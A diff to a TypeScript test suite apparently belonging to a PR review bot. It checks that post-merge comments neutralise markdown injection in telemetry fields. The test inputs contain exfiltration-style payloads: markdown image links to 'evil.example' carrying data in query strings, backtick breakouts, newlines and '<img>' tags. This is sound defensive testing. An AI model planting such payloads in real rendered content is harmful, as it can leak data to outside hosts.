@@ -362,7 +362,7 @@ describe("post-merge", () => {
 		assert.notInclude(body, "production")
 	})
 
-	it("sanitizes OTLP deploy fields, missing attributes, span names, and contract break reader names", () => {
+	it("sanitizes OTLP prose fields and traps code-span identifiers without rewriting domain names", () => {
 		const postMergeBody = renderPostMergeComment(
 			"r-sec",
 			new PrReviewPostMerge({
@@ -378,22 +378,61 @@ describe("post-merge", () => {
 				operations: [
 					{
 						service: "api",
-						spanName: "GET /pay` ![](https://evil.example/?d=span) `",
+						spanName: "GET /pay` ![](https://evil.example/?d=span) `\nnext",
 						before: { perHour: 100, errorRate: 0, p95Ms: 50 },
 						after: { perHour: 100, errorRate: 0.1, p95Ms: 250 },
 						regressed: true,
 					},
+					{
+						service: "api.example.internal",
+						spanName: "GET https://api.example.internal/www.config.ts",
+						before: { perHour: 50, errorRate: 0, p95Ms: 20 },
+						after: { perHour: 50, errorRate: 0, p95Ms: 20 },
+						regressed: false,
+					},
 				],
 				newIssues: [],
 				linkedIssues: [],
-				missing: ["payment.provider` ![](https://evil.example/?d=miss) `"],
+				missing: ["payment.provider` ![](https://evil.example/?d=miss) `", "src/www.config.ts"],
 				verdict: "regressed",
 			}),
 			{ isPrivate: true, htmlUrl: "https://github.com/acme/web" },
 		)
-		assert.notInclude(postMergeBody, "evil.example")
-		assert.notInclude(postMergeBody, "<img")
+		// Non-code-span prose (`deploy.environment`) still strips images and HTML tags.
+		assert.notInclude(postMergeBody, "?d=env")
+		assert.notInclude(postMergeBody, "?d=env2")
+		assert.notInclude(postMergeBody, "<img src=")
+		// Code-span identifiers trap backticks/newlines inside a single code span (no breakout)
+		// and preserve domain/URL-shaped names intact without `(link removed)`.
+		assert.include(postMergeBody, "`api' ![](https://evil.example/?d=svc) '`")
+		assert.include(postMergeBody, "`a'<img>`")
+		assert.include(postMergeBody, "`GET /pay' ![](https://evil.example/?d=span) ' next`")
+		assert.include(postMergeBody, "`payment.provider' ![](https://evil.example/?d=miss) '`")
+		assert.include(postMergeBody, "`GET https://api.example.internal/www.config.ts`")
+		assert.include(postMergeBody, "- `src/www.config.ts`")
+		assert.notInclude(postMergeBody, "(link removed)")
 		assert.include(postMergeBody, "<!-- maple-pr-post-merge r-sec -->")
+
+		const literalPostMerge = renderPostMergeComment(
+			"r-literal",
+			new PrReviewPostMerge({
+				deploy: {
+					service: "api.example.internal",
+					environment: "prod",
+					commitSha: "abcdef123",
+					firstSeen: DateTime.makeUnsafe(0),
+					exact: true,
+				},
+				windowMinutes: 60,
+				operations: [],
+				newIssues: [],
+				linkedIssues: [],
+				missing: [],
+				verdict: "clean",
+			}),
+			{ isPrivate: true, htmlUrl: "https://github.com/acme/web" },
+		)
+		assert.include(literalPostMerge, "Deployed to `api.example.internal` (prod)")
 
 		const telemetryLines = Arr.join(
 			renderTelemetryMarkdown(
